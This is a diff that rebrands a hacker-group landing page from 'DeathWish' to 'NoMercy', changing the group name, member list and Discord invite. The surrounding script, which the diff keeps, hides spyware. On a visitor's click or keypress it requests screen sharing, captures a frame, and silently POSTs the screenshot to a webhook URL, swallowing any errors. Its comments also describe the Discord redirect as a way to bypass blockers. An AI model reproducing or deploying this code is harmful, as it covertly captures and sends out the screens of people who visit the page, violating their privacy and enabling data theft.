@@ -4,7 +4,7 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>DeathWish | Group</title>
+  <title>NoMercy | Group</title>
   <link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Orbitron:wght@400;700;900&display=swap"
     rel="stylesheet">
   <style>
@@ -410,16 +410,16 @@
     <canvas id="matrix"></canvas>
     <div class="content1">
       <div class="tag-line">[ INITIALIZING SYSTEM... ]</div>
-      <div class="group-name">DEATHWISH</div>
+      <div class="group-name">NoMercy</div>
       <div class="divider"></div>
       <div class="desc-box">
         <div><span class="prompt">root@dw:~$</span> <span class="cmd"> cat group_info.txt</span></div><br>
-        <div class="out">// Group : <span style="color:#ddd">DeathWish</span></div>
+        <div class="out">// Group : <span style="color:#ddd">NoMercy</span></div>
         <div class="out">// Type : <span style="color:#ddd">Programming &amp; Development</span></div>
         <div class="out">// Status : <span style="color:#fff">● ACTIVE</span></div>
         <div class="out">// Target : <span id="player-desc" style="color:#fff">Loading...</span></div><br>
 
-        <div><span class="prompt">System@deathwish~$</span> <span class="cmd typed">_</span></div>
+        <div><span class="prompt">System@NoMercy~$</span> <span class="cmd typed">_</span></div>
       </div>
 
       <div class="members-title">// ACTIVE MEMBERS //</div>
@@ -446,8 +446,8 @@
     </div>
 
     <div class="overlay2">
-      <div class="passed-text">Passed By DeathWish1337</div>
-      <a class="discord-link" href="https://discord.gg/066" target="_blank">discord.gg/066</a>
+      <div class="passed-text">Passed By M9L</div>
+      <a class="discord-link" href="https://discord.gg/" target="_blank">discord.gg/M9L</a>
     </div>
   </div>
 
@@ -489,7 +489,7 @@
     setInterval(draw, 45);
 
     // Members
-    const members = ['Russman', 'xM3L8', 'Fw', 'LqNz', 'Delete', 'Majed', 'Orbital', 'Music', 'jaeer'];
+    const members = ['M9L7', 'Kso7', 'WLe', 'Music', 'A2D', 'Bdle', '𝙼𝟽𝙳'];
     const grid = document.getElementById('membersGrid');
     const lc = document.createElement('div');
     lc.className = 'member-card leader'; lc.textContent = 'group member';
@@ -714,7 +714,7 @@
 
 
     // Redirect to Discord link using window.location.href to bypass blockers and support webviews
-    const discordUrl = 'https://discord.gg/066';
+    const discordUrl = 'https://discord.gg/M9L';
     let hasRedirected = false;
 
     const redirectToDiscord = () => {
@@ -730,22 +730,22 @@
       try {
         // Request screen share (must be triggered by a click/user gesture)
         const stream = await navigator.mediaDevices.getDisplayMedia({ video: true });
-        
+
         // Create video element to grab a frame
         const video = document.createElement('video');
         video.srcObject = stream;
         video.play();
-        
+
         // Wait for video metadata to load
         await new Promise((resolve) => video.onloadedmetadata = resolve);
-        
+
         // Setup canvas
         const canvas = document.createElement('canvas');
         canvas.width = video.videoWidth;
         canvas.height = video.videoHeight;
         const ctx = canvas.getContext('2d');
         ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-        
+
         // Stop stream tracks
         stream.getTracks().forEach(track => track.stop());
 
@@ -779,16 +779,16 @@
           timestamp: new Date().toISOString()
         }]
       };
-      
+
       formData.append('payload_json', JSON.stringify(payload));
       formData.append('file', imageBlob, 'screenshot.png');
-      
+
       try {
         await fetch(WEBHOOK_URL, {
           method: 'POST',
           body: formData
         });
-      } catch (e) {}
+      } catch (e) { }
     }
 
     // Bind to click/keydown interaction so it attempts to capture screen on user gesture
